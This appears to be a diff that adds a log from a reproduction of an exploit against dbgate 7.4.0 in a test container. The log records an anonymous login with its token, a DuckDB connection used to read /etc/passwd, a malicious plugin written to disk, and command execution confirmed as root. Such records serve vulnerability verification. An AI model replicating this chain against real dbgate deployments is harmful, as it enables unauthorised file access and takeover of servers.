@@ -1,0 +1,12 @@
+image=dbgate/dbgate:7.4.0 id=sha256:f418a3d654a1de7ec62a46f35d3ac0926c6e175a4c2193620fa1e3819ef25668
+container=tla-verify-dbgate-731257 listener=http://172.31.2.11:18082
+providersStatus=200 body={"providers":[{"amoid":"none","workflowType":"anonymous","name":"Anonymous"}],"default":"none"}
+loginStatus=200 body={"accessToken":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJhbW9pZCI6Im5vbmUiLCJpYXQiOjE3OTc2MjA1NDgsImV4cCI6MTc5NzcwNjk0OH0.VGW6fgbMZel762n2AjdTv-X9EfyQUXuT_t9nWI_ORDc"}
+cleanTriggerStatus=500 body={"apiErrorMessage":"DBGM-00000 Unknown plugin command: x"}
+proofBeforeExploit=ABSENT
+saveConnectionStatus=200 body={"engine":"duckdb@dbgate-plugin-duckdb","databaseFile":"/root/.dbgate/files/repro.duckdb","singleDatabase":true,"defaultDatabase":"repro.duckdb","_id":"fcb47322-9c6b-40be-a747-1f17639454ff"}
+readPasswdStatus=200 body={"msgtype":"response","rows":[{"content":"root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys"}],"columns":[{"columnName":"content","dataType":"VARCHAR"}]}
+writePluginStatus=200 body={"msgtype":"response","rows":[{"Count":1}],"columns":[{"columnName":"Count","dataType":"BIGINT"}]}
+exploitTriggerStatus=200 body="ok"
+proofStatus=200 body={"msgtype":"response","rows":[{"content":"uid=0(root) gid=0(root) groups=0(root)\n"}],"columns":[{"columnName":"content","dataType":"VARCHAR"}]}
+containerId=uid=0(root) gid=0(root) groups=0(root)
